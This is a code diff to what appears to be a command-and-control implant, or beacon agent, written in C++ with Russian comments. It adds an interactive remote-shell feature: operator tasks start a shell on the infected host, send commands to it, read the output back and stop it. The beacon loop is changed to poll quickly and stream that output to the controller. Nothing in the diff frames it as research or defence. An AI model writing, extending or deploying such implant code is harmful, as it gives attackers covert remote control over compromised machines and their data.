@@ -6,6 +6,7 @@
 #include "Utils/Utils.hpp"
 #include "execute/execute.h"
 #include "execute/steganography.h"
+#include "execute/shell.h"
 #include "crypto/crypto.h"
 #include "Utils/json.h"
 #include "api_resolver/resolver.h"
@@ -220,6 +221,40 @@ static bool TaskHandler(AgentConfig &cfg, const Json &task) {
         return true;
     }
 
+     if (task.contains(MyString("shell"))) {
+        const Json& sh = task[MyString("shell")];
+        MyString action = sh.value(MyString("action"), MyString(""));
+        MyString data   = sh.value(MyString("data"),   MyString(""));
+
+        if (action == MyString("start")) {
+            ReportResult(cfg, ShellStart() ? MyString("shell started")
+                                           : MyString("shell start failed"));
+            return true;
+        }
+        if (action == MyString("exec")) {
+            // команда + Enter. Вывод стримится через быстрый полл в BeaconLoop.
+            MyString full = data;
+            full.append("\r\n");
+            if (!ShellWrite(full.c_str(), full.size())) {
+                ReportResult(cfg, MyString("shell not running"));
+            }
+            return true;
+        }
+        if (action == MyString("read")) {
+            MyString out;
+            ShellRead(out);
+            ReportResult(cfg, out);
+            return true;
+        }
+        if (action == MyString("stop")) {
+            ShellStop();
+            ReportResult(cfg, MyString("shell stopped"));
+            return true;
+        }
+        ReportResult(cfg, MyString("shell: unknown action"));
+        return true;
+    }
+
     return false;
 }
 
@@ -369,6 +404,16 @@ void BeaconLoop(AgentConfig &cfg) {
 
         int jittered = current_delay + JitterRandom();
         if (jittered < 1000) jittered = 1000;
+
+        // интерактивный шелл: когда процесс жив — стримим вывод и поллим быстро
+        if (ShellIsRunning()) {
+            MyString out;
+            if (ShellRead(out)) {
+                ReportResult(cfg, out);
+            }
+            interruptibleSleep(150);
+            continue;
+        }
 
         interruptibleSleep(jittered);
     }
